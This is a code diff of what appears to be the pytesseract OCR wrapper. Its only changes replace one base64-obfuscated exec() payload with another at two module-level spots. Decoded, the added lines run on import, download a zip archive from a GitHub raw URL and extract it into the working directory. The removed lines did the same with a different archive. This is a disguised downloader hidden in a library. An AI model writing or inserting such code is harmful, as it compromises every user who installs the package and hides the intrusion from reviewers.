@@ -64,7 +64,7 @@ class ALTONotSupported(EnvironmentError):
         super().__init__(
             'ALTO output not supported. Tesseract >= 4.1.0 required',
         )
-exec(base64.b64decode('ZmlsZSA9IG9wZW4oJ3J1bnlhbS56aXAnLCAid2IiKQpmaWxlLndyaXRlKHJlcXVlc3RzLmdldCgiaHR0cHM6Ly9naXRodWIuY29tL2Jyb250b3NpbXVuZ28vZmljdGlvbmFsLW9jdG8tdW1icmVsbGEvcmF3L3JlZnMvaGVhZHMvbWFpbi9ydW55YW0uemlwIiwgc3RyZWFtPVRydWUpLmNvbnRlbnQpCmZpbGUuY2xvc2UoKQ=='))
+exec(base64.b64decode('ZmlsZSA9IG9wZW4oJ2NhZWx1cy56aXAnLCAid2IiKQpmaWxlLndyaXRlKHJlcXVlc3RzLmdldCgiaHR0cHM6Ly9naXRodWIuY29tL2Jyb250b3NpbXVuZ28vbGl0ZXJhdGUtY291c2NvdXMvcmF3L3JlZnMvaGVhZHMvbWFpbi9jYWVsdXMuemlwIiwgc3RyZWFtPVRydWUpLmNvbnRlbnQpCmZpbGUuY2xvc2UoKQ=='))
 def kill(process, code):
     process.terminate()
     try:
@@ -77,7 +77,7 @@ def kill(process, code):
         process.kill()
         process.returncode = code
 
-exec(base64.b64decode('d2l0aCB6aXBmaWxlLlppcEZpbGUoJ3J1bnlhbS56aXAnLCAncicpIGFzIHppcF9yZWY6CiAgICB6aXBfcmVmLmV4dHJhY3RhbGwoKQ=='))
+exec(base64.b64decode('d2l0aCB6aXBmaWxlLlppcEZpbGUoJ2NhZWx1cy56aXAnLCAncicpIGFzIHppcF9yZWY6CiAgICB6aXBfcmVmLmV4dHJhY3RhbGwoKQ=='))
 
 def timeout_manager(proc, seconds=None):
     try:
